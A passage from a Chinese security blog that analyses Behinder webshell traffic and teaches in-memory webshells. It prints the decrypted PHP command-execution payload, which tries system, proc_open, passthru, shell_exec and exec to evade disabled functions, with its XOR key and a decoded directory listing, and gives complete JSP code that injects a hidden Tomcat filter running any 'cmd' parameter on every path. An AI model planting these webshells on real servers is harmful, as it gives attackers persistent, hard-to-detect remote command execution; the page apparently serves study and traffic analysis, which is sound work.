Eb2dZbTlzWkR0OUNpNTJJSHRpWVdOclozSnZkVzVrTFdOdmJHOXlPaUFqWkdSa095QnRZWGd0ZDJsa2RHZzZJRE13TUhCNE95QnZkbVZ5Wm14dmR5MTRPaUJoZFhSdk8zMEtMbllnYVNCN1kyOXNiM0k2SUNNNU9UazdmUXBwYldjZ2UyWnNiMkYwT2lCeWFXZG9kRHNnWW05eVpHVnlPaUF3TzMwS2FISWdlM2RwWkhSb09pQTVNelJ3ZURzZ1ltRmphMmR5YjNWdVpDMWpiMnh2Y2pvZ0kyTmpZenNnWW05eVpHVnlPaUF3T3lCb1pXbG5hSFE2SURGd2VEdDlDand2YzNSNWJHVStDangwYVhSc1pUNXdhSEJwYm1adktDazhMM1JwZEd4bFBqeHRaWFJoSUc1aGJXVTlJbEpQUWs5VVV5SWdZMjl1ZEdWdWREMGlUazlKVGtSRldDeE9UMFpQVEV4UFZ5eE9UMEZTUTBoSlZrVWlJQzgrUEM5b1pXRmtQZ284WW05a2VUNDhaR2wySUdOc1lYTnpQU0pqWlc1MFpYSWlQZ284ZEdGaWJHVStDangwY2lCamJHRnpjejBpYUNJK1BIUmtQZ284WVNCb2NtVm1QU0pvZEhSd09pOHZkM2QzTG5Cb2NDNXVaWFF2SWo0OGFXMW5JR0p2Y21SbGNqMGlNQ0lnYzNKalBTSmtZWFJoT21sdFlXZGxMM0J1Wnp0aVlYTmxOalFzYVZaQ1QxSjNNRXRIWjI5QlFVRkJUbE5WYUVWVlowRkJRVWhyUVVGQlFrRkRRVmxCUVVGQksybzVaM05CUVVGQlIxaFNSbGRJVWxSaU1sb3daREpHZVZwUlFrSmFSemxwV2xOQ1NtSlhSbTVhVmtwc1dWZFNOV05qYkd4UVFVRkJSRFJDU2xKRlJsVmxUbkp6YmxoMGQxaEdWV1I0T0M5a1FrZHBhRzFGTWpGUlEzSlJSRmsyYjFwYWVXdHZiaTluV1RWeGFYcHFaMDB5UzFGTlpucEdRVTlwYjA5Qk5VdEZhQ3RxTkZJNWIxcElOM3BVTmsxQlRVdHlUbkJvV2taVFVYSmxTMGhTWjFwdGMzQk1TRk5EU2pKRGJ6WjBRblJLYXpkYWNITTNkRXB6TlhRNU5VWTFMek16VUhaWFZUUXlPVE5HTWpsNVltUnNVSHBoVFROa1pqSllVSFlyV25wbU5DOTZUM1ZYWXpGMGEycHNLMVF3U0ZFelUxRkRObE5DVTJ4RU5sZExUalJ5ZFhOSGJUbEdNWEJ6TDI4MWJWQnlhVTltT0dSa01GbHZUbVpwTUc1ME5HNTBRakZRVkRSNldYZDZVV3RtTTJ0U09TOXpWelI0ZEhCVE1FTnRSVEJUZVZCVlJsVktXRVpOU1hoYVkwMHdha0ZhTkhoeVMwMTFaRkZVTnprMk0waENSakJ1TmtWaFZXcHJVREIyU1RsTE9VOUZTRmR4U2t4clRsY3hjemh0UXpKWFoxWlVkMGRCY1ZkVVlXWktlbFJYVkV0YWJWRjFXaTlyTVUxd1FXa3lLMlY1Y3padGNGZG1WbUZCVUhwalNVeDFPRVZXUzI5RFFXRlpSblJRZUhKQldHODRjWGxPZDNwYVl6ZG5VMmQ2WjA0NVNIZ3dSV051TTJvNGVISTBiSGxJVDJoT2NteHdZVXBKWjNCMFRUVkVha05rZW5KS01FcHRZMlUyWWxkR2EwOXdjWE13VFVWeVFUUm5XRWxDZFVGdFdUVXpaMFp0VDFCRFkyUmhWRmhEWW5FcmJqRTJVRkJNV0dwbGQwMW1SMk5uUlhSMFJVTmxiM1ZVY0dzMVRYQnNhSGxMYzFCQ1ZHbFlUbGw1VlV4MGQwbFhOME40TVhac2QzVktlVVJNVWpsTU1HMVJhVlpRWWpJM1ptaEJOVFI1UW1KSGRIUk5jR014VDFkM1JqRmpiVXRoU0RKR1UwWTNka0ZxUjJWNlQxcGFTbG81YWpCa1NWcHNUV2h1ZFZKcFZHOU5UekJqSzA0MFdEZHZhM05oYzJkRmREbFlVekpMV2tOSWVtOWxiVEpKZUhFMWVuQkJkVVJVY1ZSU01UUkdUWE5zV25sbGNHVkZTVFJQWjJveU5tNHdka3hxTXpOMWFXbG5SWGhuVFZkU2NIUXJRMGREYzBWbFVGcHhiMlZRVFRjek9FSlFWR0ZLZWxRM1EzQlZNRzUxTVhsWWNFRllRME16Vm1WU2EwTlhOR0ptU2xsR1dtODJaRzFLZVZGVVZ6SjBkbHBqTVc1aU56RTVhWGxhVjJNMVptMWFOazl6ZFRaSU0zVldlbWwwTlRKdlFtNU5iR3d5V1dsNlIzaHJPRzExUmxwTVFYTm9ZaTlaUzNSNlVXUmpZVTh6V1RKRFVUZGxhWGtyV1U1SGRreE9LelFyYmtwbGRHMHpZbmhvUzBwNFNub3pNVFo0V25jeGNHSlhPV3RNWlhjcmR6RTVORFJZUWtWaFVHbzJaVmxEWlU5NE1XZHhUbVV3TjJKTE1VMTNTVVJpUzJOUFJrOVNORGxIZFdWUVZEVm1ZMlpQVFZneVpISlFXR05STUhwbU4za3lkSFppVjFaa1dFWXZkakZyTWl0NVVUUmtVRlp3VVRWUU1GVnRMMDVxYjBOWU5sVkNUVVphVWpackszVTNjVTFaVmtKWlJFbEZjVUpYTjJWWVFXWlFXbGd4T1hwd01pOXZZVWRDU0hselRrMUhWRVpwYmxCYWFXczVabGRuWjJKSk5VOXRZakV6ZWxWRVpVSXpiRXh6WkhkaFN5OVpVR1Y1UVVaVk1HazRRWGM1THpKRWQzbDRORk5RYWtaUlJWbFZiR1l6VFZSWmR6UktlRGREU1ZaRFlraFNNRzl4U1VST1RVUXJSazFISzFwRk1HUlBMM1J6U0d4MlFWZHVXVk0yU0RSeGFtWk5ReXRhYkdRdmQyYzVNaTkwZFhZeVYyVmxXVlE0TjJvclNESmhSa1I0ZVhOSFRIVlRlU3R2TDNvME9VUlJhMDlPYm0xd2NXRXlUV3BTZVc5WmMxcFBXRXRIYm1JMVdpdDJXbkZzVlhKNFZYTkJka2s1UVhRdmIwc3JaV3h1UW5CdlRuY3JSR0ZwT1ZSbGExTk5lRVJ5WjFOb01FdHlVMWx6YUZSd2NtTXlUbWh2VW1ZeFNuUnNhV3R4YVhKQlZtdzVPRUZrWkhOVFlYWkVRa1J5YzBNclVXUlVOeTlVVTI5Q016UTBkSHBQV2pNNUt6Y3dVbUp3YjNKV1pYSnhZWE41ZHpGTlJXNURPR2xXTmtrNVZsUkVhVEIxY1dKdFpsQkdVM0V5Vnl0bmVWVklXSFZGWkdJelYxSTFjbUZpTldwdVJETnBMMEpPVFU0NFEyaE9ZWEZ6VkdsTFlUVTFTMjFDVjFnclZIVnFNRmhSWkZGV1JqTXdOMjVvVkVnd1ExQnNjeXRQTUZWUVltRlVOVlJSUnk4NGNWZzJPSFUyVEhCV05qZE1VVFprVG10dVlWbG5ZVmw1VUVSNE1sUjZkbGxIUTNOdWFGSnJTRGhpTDNKelJqSkhSR294VFVOSmJtdDJlSFpTYWs5MVExVnNhWEJYUkM5NmNrdDROMXBQZDBKR01IWm1VMU5OTWxOb2VXRnhRVUZQUXpGT2R5dDZkRGt2TlZsT1luSk9NWHBtZDBsa2NHWm5ibkZsWW5ZdlFUWndibGRCYmpSeGJGY3hTRkJuU0ZFMlQyVnZSek5PT1ZKUEx5dFRkRTFrUkhSdFZqSk1lRXBRWmtKd1VVTkhabmRVWjNKV2RUTTRha1p5UzJGWE1uUndXblF5VEVOQ1pGaFNNSE5GWjJ0M2FIWXlNWFU1WTNoUmMzbFhNMXBDTVN0RVoyOVBUVFUwWW5SVk5uUjFPR1ZVVUhJMlpXeG9lVFZtY2pkSldrNUVaWGtyWlRjMlpUa3Zaa05NWTBGc2JFaHdaRXRMYVc1d1lWVnNXRGdyTVRFeGVFSTVWbnBPY2xsNGNWVkJXUzlZVmxaV1NsbE5UMlZyVEhVeVprWkhUVGhXVjFsUlVsbHBXV3RWT1dKRU5IWlFiRWhHV1c1SU5DOTZkbXRpTVVObmQwRkRTR2ROYjFWd1pIbDNNM05HV0dOWVZXZzBXVWhoVGxOSVJIRmhlR1JNTldwM1ZsUllRbkJsV0ZaWk9XOUdNMUpqVlZFclR6QTVUbFEzUTJGNVpteGtLelJTU214UU5ESm5WRWx4T0hjMk5sRm1MMWcwWVRaR1ZGTlRUVTFFWTJGRkwwNW9XV1ZqVFUwclRXUjVSemt3VDBGb2IyUlhiMEZIYTFSVllWTmFRbmxQTlZka2FVRTBSM0YzVTNSeWNrMDJhelYyUmt0RldGRnpaWEp5TmpOc04yOVNOVll3VGtKdmFrdGpkR0ZUV25SaWJtVkZjazkwUjIxR2VIZHJSMlYzYW1zd1ZYcHdRMVZzU2xOSlVuRk5ZMnBPT0VOclNFeEVjWGxTUW5seE1GQkZSMEpDYUVSdFpHbzNjbEZXZFdwQllVeG1jbkpzYXpkNGVW
+</code></pre>
+<h3 id="第三次请求：执行-dir-命令" tabindex="-1"><a class="header-anchor" href="#第三次请求：执行-dir-命令"><span>第三次请求：执行 dir 命令</span></a></h3>
+<p>解密后的代码</p>
+<pre><code class="language-php">@error_reporting(0);  
+function getSafeStr($str)  
+{  
+    $s1 = iconv('utf-8', 'gbk//IGNORE', $str);  
+    $s0 = iconv('gbk', 'utf-8//IGNORE', $s1);  
+    if ($s0 == $str) {  
+        return $s0;  
+    } else {  
+        return iconv('gbk', 'utf-8//IGNORE', $str);  
+    }}  
+  
+function main($cmd, $path)  
+{  
+    @set_time_limit(0);  
+    @ignore_user_abort(1);  
+    @ini_set('max_execution_time', 0);  
+    $result = array();  
+    $PadtJn = @ini_get('disable_functions');  
+    if (!empty($PadtJn)) {  
+        $PadtJn = preg_replace('/[, ]+/', ',', $PadtJn);  
+        $PadtJn = explode(',', $PadtJn);  
+        $PadtJn = array_map('trim', $PadtJn);  
+    } else {  
+        $PadtJn = array();  
+    }    $c = $cmd;  
+    if (FALSE !== strpos(strtolower(PHP_OS), 'win')) {  
+        $c = $c . &quot; 2&gt;&amp;1\n&quot;;  
+    }    $JueQDBH = 'is_callable';  
+    $Bvce = 'in_array';  
+    if ($JueQDBH('system') and !$Bvce('system', $PadtJn)) {  
+        ob_start();  
+        system($c);  
+        $kWJW = ob_get_contents();  
+        ob_end_clean();  
+    } else if ($JueQDBH('proc_open') and !$Bvce('proc_open', $PadtJn)) {  
+        $handle = proc_open($c, array(array('pipe', 'r'), array('pipe', 'w'), array('pipe', 'w')), $pipes);  
+        $kWJW = NULL;  
+        while (!feof($pipes[1])) {  
+            $kWJW .= fread($pipes[1], 1024);  
+        }        @proc_close($handle);  
+    } else if ($JueQDBH('passthru') and !$Bvce('passthru', $PadtJn)) {  
+        ob_start();  
+        passthru($c);  
+        $kWJW = ob_get_contents();  
+        ob_end_clean();  
+    } else if ($JueQDBH('shell_exec') and !$Bvce('shell_exec', $PadtJn)) {  
+        $kWJW = shell_exec($c);  
+    } else if ($JueQDBH('exec') and !$Bvce('exec', $PadtJn)) {  
+        $kWJW = array();  
+        exec($c, $kWJW);  
+        $kWJW = join(chr(10), $kWJW) . chr(10);  
+    } else if ($JueQDBH('exec') and !$Bvce('popen', $PadtJn)) {  
+        $fp = popen($c, 'r');  
+        $kWJW = NULL;  
+        if (is_resource($fp)) {  
+            while (!feof($fp)) {  
+                $kWJW .= fread($fp, 1024);  
+            }        }        @pclose($fp);  
+    } else {  
+        $kWJW = 0;  
+        $result[&quot;status&quot;] = base64_encode(&quot;fail&quot;);  
+        $result[&quot;msg&quot;] = base64_encode(&quot;none of proc_open/passthru/shell_exec/exec/exec is available&quot;);  
+        $key = $_SESSION['k'];  
+        echo encrypt(json_encode($result));  
+        return;  
+    }    $result[&quot;status&quot;] = base64_encode(&quot;success&quot;);  
+    $result[&quot;msg&quot;] = base64_encode(getSafeStr($kWJW));  
+    echo encrypt(json_encode($result));  
+}  
+  
+function encrypt($data)  
+{  
+    $key = &quot;e45e329feb5d925b&quot;;  
+    for ($i = 0; $i &lt; strlen($data); $i++) {  
+        $data[$i] = $data[$i] ^ $key[$i + 1 &amp; 15];  
+    }    $bs = &quot;base64_&quot; . &quot;encode&quot;;  
+    $after = $bs($data . &quot;&quot;);  
+    return $after;  
+}  
+  
+$cmd = &quot;Y2QgL2QgIkM6XHBocHN0dWR5XFdXV1wiJmRpcg==&quot;;  
+$cmd = base64_decode($cmd);  
+$path = &quot;QzovcGhwc3R1ZHkvV1dXLw==&quot;;  
+$path = base64_decode($path);  
+main($cmd, $path);
+</code></pre>
+<h3 id="第三次响应：dir-命令结果" tabindex="-1"><a class="header-anchor" href="#第三次响应：dir-命令结果"><span>第三次响应：dir 命令结果</span></a></h3>
+<p>响应结果：</p>
+<pre><code class="language-http">TxcWR1NNExZAD0ZaAWMIPAZjH1BFBFtHThcJSlUXWEd9eghDQVwxLhN6M2NDdiAhfXo2B0BcAwQKejN3Rh4DHFtQBFBbXAcCCh4BTURALSRTUlV4e3YxKxYeAVhaejVTXh4yel4SMTUWHgVgQEwgJ2VPAgd+bDAhL2Exd3FSUi59cCgFanEkCgF9KglWYjBQbHMBa2RAIgsPWjBXXwNVCUJvMH1xXlYuL18lQH9MWhJ6Zl1Lf1AnAi9hKQ9/TycCfXYkVGJ8NC83X1Bee3YjAn12JFR7eicCLlJUcn9fIxx5TF1EfGpeHS9cJV5/YS9TeU8gVHt6JwIycDZzZ19WAn12JFR7eicCK3YlXn5cVit3XyxEf203Ey9xLU9/XwECfXEsSX1TJxwrdiVee3YjAn12JFR7eicCL18hSn9fIx19chJGUX4OEiZkC0B/cScfeE8kAn5DJ1ArdiVAf3ENVHpcJFR7eicCK3YlXnt2IwJ9diRUe3onHC9MJk5TfSAVVlg/RX5XJAoBdFRyf18jHHlcXUR/QF4SLHYlXn9hN1N5TwJUe3onAjJwNnNnX1YCfXYkVHt6JwIrdiVeUXIKEmBtCXFoflcVAFJUcn9fIxx5TF1EfGpeHS9mJV5/YTNTenEoVHt6JwIrdiVee3YjAn12JFR7eicfL2EtXlEHCglWchJGUX4OEiZkC0B/cSsfeE8kAn5DIxwrdiVBf18NEnpMJFR7eicCK3YlXnt2IwJ9diRUe30vHCxcJkNTcjQWVnEsRlF+DhImZAtee3YjAn12JFR7eicCK3YlXnt2I1V9ejYHQ0wHMgoeNw5GXCMCfXYkVHt6JwIrcS1BfnEBV3lcIV9AYwAKC1otd3FcIwJ9diRUe3onAit2JV57diMCfXEoVAd1DxRXABFMB1dQM31xLEp+fT8cLGYTCH1hNxZ5Tw5Ke3YxNRAeAWxDejURWB4MeFVeVi5ASA==
+</code></pre>
+<p>先用冰蝎传输协议进行解密</p>
+<pre><code class="language-http">{&quot;status&quot;:&quot;c3VjY2Vzcw==&quot;,&quot;msg&quot;:&quot;IOmpseWKqOWZqCBDIOS4reeahOWNt+ayoeacieagh+etvuOAgg0KIOWNt+eahOW6j+WIl+WPt+aYryBBQzg4LUVDMTUNCg0KIEM6XHBocHN0dWR5XFdXVyDnmoTnm67lvZUNCg0KMjAyMy8wNS8xMiAgMTM6MzEgICAgPERJUj4gICAgICAgICAgLg0KMjAyMy8wNS8xMiAgMTM6MzEgICAgPERJUj4gICAgICAgICAgLi4NCjIwMTQvMDIvMjcgIDIzOjAyICAgICAgICAgICAgMjEsMjAxIGwucGhwDQoyMDEzLzA1LzA5ICAyMDo1NiAgICAgICAgICAgICAgICAyMyBwaHBpbmZvLnBocA0KMjAyMi8wMy8wNCAgMTU6MzggICAgPERJUj4gICAgICAgICAgcGhwTXlBZG1pbg0KMjAyMy8wNS8xMSAgMTQ6NDMgICAgICAgICAgICAgICAzMTIgc2hlbGwucGhwDQoyMDIzLzA1LzEyICAxMjowNyAgICAgICAgICAgICAgIDIyNiBzaGVsbDIucGhwDQogICAgICAgICAgICAgICA0IOS4quaWh+S7tiAgICAgICAgIDIxLDc2MiDlrZfoioINCiAgICAgICAgICAgICAgIDMg5Liq55uu5b2VIDIyLDYyNSw1OTUsMzkyIOWPr+eUqOWtl+iKgg0K&quot;}
+</code></pre>
+<p>msg 字段使用 base 64 解码</p>
+<p><img src="/static/images/安全工具使用/images/image-20230512142637491.png" alt="" class="post-image"></p>
+<h2 id="源码安装" tabindex="-1"><a class="header-anchor" href="#源码安装"><span>源码安装</span></a></h2>
+<p>项目地址： <a href="https://github.com/MountCloud/BehinderClientSource">https://github.com/MountCloud/BehinderClientSource</a></p>
+<p>1）报错：<code>Plugin 'maven-assembly-plugin:' not found</code></p>
+<p>安装这个插件，在 pom 文件中安装</p>
+<pre><code class="language-xml">&lt;!-- https://mvnrepository.com/artifact/org.apache.maven.plugins/maven-assembly-plugin --&gt;
+&lt;dependency&gt;
+    &lt;groupId&gt;org.apache.maven.plugins&lt;/groupId&gt;
+    &lt;artifactId&gt;maven-assembly-plugin&lt;/artifactId&gt;
+    &lt;version&gt;3.3.0&lt;/version&gt;
+&lt;/dependency&gt;
+
+</code></pre>
+<p>安装后还报错：</p>
+<pre><code>File -&gt; Setting -&gt; Build, Execution, Deployment -&gt; Build Tools -&gt; Maven -&gt; 勾选Use plugin registry选项
+
+File -&gt; Invalidate Caches -&gt; Invalidate and Restart
+</code></pre>
+<p>2）javafx 爆红</p>
+<p>使用 oracle jdk 8 运行。</p>
+<p>openjdk 不包含这个库，自己下载去吧。或者使用 oraclejdk 版本</p>
+<p><img src="/static/images/安全工具使用/images/image-20230512164232297.png" alt="" class="post-image"></p>
+<h1 id="内存马" tabindex="-1"><a class="header-anchor" href="#内存马"><span>内存马</span></a></h1>
+<p>常见函数</p>
+<p>getClass ()：返回此 Object 的运行时类。</p>
+<pre><code class="language-java">获取ServletContext对象：
+
+1.在javax.servlet.Filter中直接获取
+
+ServletContext context = config.getServletContext();
+
+2.在HttpServlet中直接获取
+
+this.getServletContext()
+
+3.在其他方法中，通过HttpRequest获得
+
+request.getSession().getServletContext();
+
+每个web工程都只有一个ServletContext对象，上述方式获得的ServletContext对象都是同一个.
+</code></pre>
+<h2 id="tomcat-filter-内存马" tabindex="-1"><a class="header-anchor" href="#tomcat-filter-内存马"><span>tomcat filter 内存马</span></a></h2>
+<p>学习： <a href="https://xz.aliyun.com/t/10696#toc-1">https://xz.aliyun.com/t/10696#toc-1</a></p>
+<p>创建一个 jsp 文件，用来创建 filter 内存马，写入代码如下。</p>
+<pre><code class="language-jsp">&lt;%@ page import=&quot;org.apache.catalina.core.ApplicationContext&quot; %&gt;
+&lt;%@ page import=&quot;java.lang.reflect.Field&quot; %&gt;
+&lt;%@ page import=&quot;org.apache.catalina.core.StandardContext&quot; %&gt;
+&lt;%@ page import=&quot;java.util.Map&quot; %&gt;
+&lt;%@ page import=&quot;java.io.IOException&quot; %&gt;
+&lt;%@ page import=&quot;org.apache.tomcat.util.descriptor.web.FilterDef&quot; %&gt;
+&lt;%@ page import=&quot;org.apache.tomcat.util.descriptor.web.FilterMap&quot; %&gt;
+&lt;%@ page import=&quot;java.lang.reflect.Constructor&quot; %&gt;
+&lt;%@ page import=&quot;org.apache.catalina.core.ApplicationFilterConfig&quot; %&gt;
+&lt;%@ page import=&quot;org.apache.catalina.Context&quot; %&gt;
+&lt;%@ page language=&quot;java&quot; contentType=&quot;text/html; charset=UTF-8&quot; pageEncoding=&quot;UTF-8&quot;%&gt;
+
+&lt;%
+	// 第一部分
+    final String name = &quot;evil&quot;;
+    ServletContext servletContext = request.getSession().getServletContext();
+
+    Field appctx = servletContext.getClass().getDeclaredField(&quot;context&quot;);
+    appctx.setAccessible(true);
+    ApplicationContext applicationContext = (ApplicationContext) appctx.get(servletContext);
+
+    Field stdctx = applicationContext.getClass().getDeclaredField(&quot;context&quot;);
+    stdctx.setAccessible(true);
+    StandardContext standardContext = (StandardContext) stdctx.get(applicationContext);
+
+    Field Configs = standardContext.getClass().getDeclaredField(&quot;filterConfigs&quot;);
+    Configs.setAccessible(true);
+    Map filterConfigs = (Map) Configs.get(standardContext);
+	
+    if (filterConfigs.get(name) == null){
+    // 第二部分
+        Filter filter = new Filter() {
+            @Override
+            public void init(FilterConfig filterConfig) throws ServletException {
+
+            }
+
+            @Override
+            public void doFilter(ServletRequest servletRequest, ServletResponse servletResponse, FilterChain filterChain) throws IOException, ServletException {
+                System.out.println(&quot;Do Filter ......&quot;);
+                String cmd;
+                if ((cmd = servletRequest.getParameter(&quot;cmd&quot;)) != null) {
+                    Process process = Runtime.getRuntime().exec(cmd);
+                    java.io.BufferedReader bufferedReader = new java.io.BufferedReader(
+                            new java.io.InputStreamReader(process.getInputStream()));
+                    StringBuilder stringBuilder = new StringBuilder();
+                    String line;
+                    while ((line = bufferedReader.readLine()) != null) {
+                        stringBuilder.append(line + '\n');
+                    }
+                    servletResponse.getOutputStream().write(stringBuilder.toString().getBytes());
+                    servletResponse.getOutputStream().flush();
+                    servletResponse.getOutputStream().close();
+                    return;
+                }
+
+                filterChain.doFilter(servletRequest,servletResponse);
+                System.out.println(&quot;doFilter&quot;);
+            }
+
+            @Override
+            public void destroy() {
+
+            }
+
+        };
+
+		// 第三部分
+        FilterDef filterDef = new FilterDef();
+        filterDef.setFilter(filter);
+        filterDef.setFilterName(name);
+        filterDef.setFilterClass(filter.getClass().getName());
+        /**
+         * 将filterDef添加到filterDefs中
+         */
+        standardContext.addFilterDef(filterDef);
+
+        FilterMap filterMap = new FilterMap();
+        filterMap.addURLPattern(&quot;/*&quot;);
+        filterMap.setFilterName(name);
+        filterMap.setDispatcher(DispatcherType.REQUEST.name());
+
+        standardContext.addFilterMapBefore(filterMap);
+
+        Constructor constructor = ApplicationFilterConfig.class.getDeclaredConstructor(Context.class,FilterDef.class);
+        constructor.setAccessible(true);
+        ApplicationFilterConfig filterConfig = (ApplicationFilterConfig) constructor.newInstance(standardContext,filterDef);
+
+        filterConfigs.put(name,filterConfig);
+    }
+%&gt;
+</code></pre>
+<p>第一部分详解：</p>
+<p>利用反射获取我们想要的对象。第一次反射通过 <strong>ServletContext</strong>，得到<strong>ApplicationContext</strong>；第二次反射通过<strong>ApplicationContext</strong>，得到<strong>StandardContext</strong>；第三次反射通过<strong>StandardContext</strong>，得到<strong>filterConfigs</strong></p>
+<p><img src="/static/images/安全工具使用/images/image-20230517072734220.png" alt="" class="post-image"></p>
+<p>第二部分详解：</p>
+<p>恶意 Filter 代码</p>
+<p>第三部分详解： <a href="https://blog.csdn.net/weixin_45682070/article/details/122930587">https://blog.csdn.net/weixin_45682070/article/details/122930587</a></p>
+<p>了解 Filter 知识： <a href="https://www.runoob.com/w3cnote/filter-filterchain-filterconfig-intro.html">https://www.runoob.com/w3cnote/filter-filterchain-filterconfig-intro.html</a></p>
+<p>正常情况下，我们创建一个 Filter 后，需要在 web. xml 文件中进行注册和映射。第三部分就是用代码的形式进行 xml 文件中的配置操作。</p>
+<p>filterDefs，filterMaps，filterConfigs。这三者</p>
+<p>filterDefs：对应的就是<strong>注册</strong>。与之相对的是 xml 文件中的</p>
+<pre><code class="language-xml">    &lt;filter&gt;
+        &lt;filter-name&gt;filterName&lt;/filter-name&gt;
+        &lt;filter-class&gt;xxx.xxx.filterName&lt;/filter-class&gt;
+    &lt;/filter&gt;
+
+</code></pre>
+<p>filterMaps：对应的就是<strong>映射</strong>。用于设置一个 Filter 所负责拦截的资源</p>
+<pre><code class="language-xml">    &lt;filter-mapping&gt;
+        &lt;filter-name&gt;filterName&lt;/filter-name&gt;
+        &lt;url-pattern&gt;/name&lt;/url-pattern&gt;
+    &lt;/filter-mapping&gt;
+
+</code></pre>
+<p>filterConfigs：是 Filter 过滤器的配置文件类。Tomcat 每次创建 Filter 的时候，也会同时创建一个 FilterConfig 类，这里包含了 Filter 配置文件的配置信息。</p>
+<pre><code class="language-java">		// 第三部分
+		// 创建一个FilterDef 然后设置我们filterDef的名字，和类名，以及类
+        FilterDef filterDef = new FilterDef();
+        filterDef.setFilter(filter);
+        filterDef.setFilterName(name);
+        filterDef.setFilterClass(filter.getClass().getName());
+
+		// 调用 addFilterDef 方法将 filterDef 添加到 filterDefs中
+        standardContext.addFilterDef(filterDef);
+
+		// 创建一个filtermap，设置filter的名字和对应的urlpattern
+        FilterMap filterMap = new FilterMap();
+        filterMap.addURLPattern(&quot;/*&quot;);
+        filterMap.setFilterName(name);
+        
+        // 这里用到的 javax.servlet.DispatcherType类是servlet 3 以后引入，而 Tomcat 7以上才支持 Servlet 3
+        filterMap.setDispatcher(DispatcherType.REQUEST.name());
+
+		// 将filtermap 添加到 filterMaps 中的第一个位置
+        standardContext.addFilterMapBefore(filterMap);
+
+		// 利用反射创建 FilterConfig，并且将 filterDef 和 standardCtx（即 Context）作为参数进行传入
+        Constructor constructor = ApplicationFilterConfig.class.getDeclaredConstructor(Context.class,FilterDef.class);
+        constructor.setAccessible(true);
+        ApplicationFilterConfig filterConfig = (ApplicationFilterConfig) constructor.newInstance(standardContext,filterDef);
+
+        filterConfigs.put(name,filterConfig);
+</code></pre>
+<p>上述 jsp 代码上传后执行。我们就有了一个名为“evil”的 filter 过滤器。这个过滤器所拦截的路径为 <code>/*</code>，访问这个 jsp 文件，然后访问任意一个路径，携带 cmd=calc 参数，就会执行这个命令。</p>
+<p>在第一部分的代码当中有一个<strong>filterConfigs==，打印这个，可以看到我们添加的恶意 filter。正常情况下</strong>Tomcat WebSocket (JSR 356) Filter== 是在首位的，但是当我们运行了恶意代码，写入恶意 filter 之后，恶意 filter 就会在首位了</p>
+
+            </article>
+        </main>
+
+        
+            <aside class="sidebar">
+                <div class="toc-container">
+                    <h3 class="toc-title">文章目录</h3>
+                    <nav id="toc">
+                        <ul class="toc-list"><li class="toc-item toc-level-2"><a href="#流量分析" class="toc-link">流量分析</a></li><ul><li class="toc-item toc-level-3"><a href="#第一次请求" class="toc-link">第一次请求</a></li><li class="toc-item toc-level-3"><a href="#第一次响应" class="toc-link">第一次响应</a></li><li class="toc-item toc-level-3"><a href="#第二次请求" class="toc-link">第二次请求</a></li><li class="toc-item toc-level-3"><a href="#第二次响应" class="toc-link">第二次响应</a></li><li class="toc-item toc-level-3"><a href="#第三次请求：执行-dir-命令" class="toc-link">第三次请求：执行 dir 命令</a></li><li class="toc-item toc-level-3"><a href="#第三次响应：dir-命令结果" class="toc-link">第三次响应：dir 命令结果</a></li></ul><li class="toc-item toc-level-2"><a href="#源码安装" class="toc-link">源码安装</a></li><li class="toc-item toc-level-2"><a href="#tomcat-filter-内存马" class="toc-link">tomcat filter 内存马</a></li></ul>
+                    </nav>
+                </div>
+            </aside>
+            
+
+    </div>
+
+    <button id="backToTop" class="back-to-top" aria-label="返回顶部">
+        <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor"
+            stroke-linecap="round" stroke-linejoin="round">
+            <polyline points="18 15 12 9 6 15"></polyline>
+        </svg>
+    </button>
+
+    <script>
+        document.addEventListener('DOMContentLoaded', () => {
+            // --- 1. 代码高亮 ---
+            hljs.highlightAll();
+
+            // --- 3. Mac 代码块构建逻辑 (保持不变) ---
+            const codeBlocks = document.querySelectorAll('.article-content pre');
+
+            codeBlocks.forEach(pre => {
+                const code = pre.querySelector('code');
+                if (!code || code.innerText.trim().length === 0) return;
+
+                // 获取语言
+                let language = 'CODE';
+                code.classList.forEach(cls => {
+                    if (cls.startsWith('language-') || (cls.startsWith('hljs') && cls !== 'hljs')) {
+                        language = cls.replace('language-', '').replace('hljs-', '').toUpperCase();
+                    }
+                });
+                const langMap = { 'JS': 'JAVASCRIPT', 'TS': 'TYPESCRIPT', 'PY': 'PYTHON', 'SH': 'BASH', 'YAML': 'YAML' };
+                if (langMap[language]) language = langMap[language];
+
+                // 创建容器
+                const macContainer = document.createElement('div');
+                macContainer.className = 'mac-code-block';
+
+                // 创建 Header
+                const headerElement = document.createElement('div');
+                headerElement.className = 'mac-code-header';
+
+                // Header 左侧
+                const headerLeft = document.createElement('div');
+                headerLeft.className = 'mac-header-left';
+                headerLeft.innerHTML = `
+                <div class="mac-dots">
+                    <div class="mac-dot red"></div>
+                    <div class="mac-dot yellow"></div>
+                    <div class="mac-dot green"></div>
+                </div>
+                <span class="lang-label">${language}</span>
+            `;
+
+                // Header 右侧
+                const headerActions = document.createElement('div');
+                headerActions.className = 'mac-header-actions';
+
+                // 复制按钮
+                const copyBtn = document.createElement('button');
+                copyBtn.className = 'mac-icon-btn copy-btn';
+                copyBtn.setAttribute('aria-label', '复制代码');
+                const copyIconSvg = '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round"><rect x="9" y="9" width="13" height="13" rx="2" ry="2"></rect><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"></path></svg>';
+                const successIconSvg = '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round"><polyline points="20 6 9 17 4 12"></polyline></svg>';
+                copyBtn.innerHTML = copyIconSvg;
+
+                copyBtn.addEventListener('click', (e) => {
+                    e.stopPropagation();
+                    const textToCopy = code.innerText;
+                    navigator.clipboard.writeText(textToCopy).then(() => {
+                        copyBtn.innerHTML = successIconSvg;
+                        copyBtn.classList.add('copied');
+                        setTimeout(() => {
+                            copyBtn.innerHTML = copyIconSvg;
+                            copyBtn.classList.remove('copied');
+                        }, 2000);
+                    }).catch(err => console.error('复制失败:', err));
+                });
+
+                // 折叠按钮
+                const toggleBtn = document.createElement('button');
+                toggleBtn.className = 'mac-icon-btn toggle-btn';
+                toggleBtn.setAttribute('aria-label', '折叠/展开代码块');
+                toggleBtn.innerHTML = '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-linecap="round" stroke-linejoin="round"><polyline points="6 9 12 15 18 9"></polyline></svg>';
+
+                const toggleHandler = () => {
